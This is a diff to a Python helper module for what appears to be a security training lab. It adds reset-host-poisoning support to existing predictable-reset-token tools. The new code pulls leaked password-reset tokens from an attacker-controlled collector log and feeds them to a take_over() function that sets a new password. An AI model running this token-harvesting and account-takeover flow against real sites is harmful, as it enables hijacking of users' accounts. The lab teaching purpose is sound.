@@ -1,8 +1,10 @@
-"""Plumbing for the predictable-reset-token tools (reset-recipe.py, reset-guess.py, reset-sandwich.py).
+"""Plumbing for the reset-link tools: A07's predictable-reset-token (reset-recipe.py, reset-guess.py, reset-sandwich.py)
+and A04's reset-host-poisoning (reset-loot.py).
 
-The tools hold the lesson's idea (how the token is made, which values to try); this module holds the HTTP: asking the
-portal for a reset link, reading the links in Anna's own Fjordpost mailbox, and trying a link. Lab addresses only:
-the portal at http://portal:3000 and Fjordpost Mail at http://10.68.0.15:8025, never through a proxy. Any error ends
+The tools hold the lesson's idea (how the token is made, which values to try, where a caught link is); this module holds
+the HTTP: asking the portal for a reset link, reading the links in Anna's own Fjordpost mailbox, reading the attacker's
+own collector log, and trying a link. Lab addresses only: the portal at http://portal:3000, Fjordpost Mail at
+http://10.68.0.15:8025 and the collector's log at http://10.68.0.20:8000/log.txt, never through a proxy. Any error ends
 the tool with one line, never a stack trace.
 """
 
@@ -17,7 +19,11 @@ import urllib.request
 from email.utils import parsedate_to_datetime
 
 PORTAL = "http://portal:3000/v/predictable-reset-token/%s/"
+# Any reset lesson's mode, by variant and mode (A04's reset-host-poisoning); PORTAL above is A07's.
+PORTAL_V = "http://portal:3000/v/%s/%s/"
 MAIL = "http://10.68.0.15:8025/"
+# The attacker's own collector: its log holds every /oob/ request, path and query included.
+COLLECTOR_LOG = "http://10.68.0.20:8000/log.txt"
 TIMEOUT = 10
 MODES = ("vulnerable", "naive", "fixed")
 CUSTOMER = re.compile(r"[a-z][a-z0-9.]{0,40}")
@@ -79,10 +85,20 @@ def opens(mode, token):
     return "Choose a new password" in _open(_browser(), PORTAL % mode + "reset/choose?token=" + token)[2]
 
 
-def take_over(mode, token, password):
+def take_over(mode, token, password, variant="predictable-reset-token"):
     """Choose `password` through the link; the portal's own answer when it changed, else a short refusal."""
-    body = _open(_browser(), PORTAL % mode + "reset/choose", {"token": token, "secret": password})[2]
+    body = _open(_browser(), PORTAL_V % (variant, mode) + "reset/choose", {"token": token, "secret": password})[2]
     return CHANGED if CHANGED in body else "the portal did not change the password"
+
+
+def collected_token(variant, mode):
+    """The newest reset token the collector logged under /oob/<mode>/ for `variant`'s `mode` (a 64-hex strong token)."""
+    log = _open(_browser(), COLLECTOR_LOG)[2]
+    link = r" (?:GET|HEAD|POST) /oob/%s/v/%s/%s/reset/choose\?token=([0-9a-f]{64}) " % (re.escape(mode), re.escape(variant), re.escape(mode))
+    found = re.findall(link, log)
+    if not found:
+        raise RuntimeError("no token for %s in the collector's log" % mode)
+    return found[-1]
 
 
 class Mailbox:
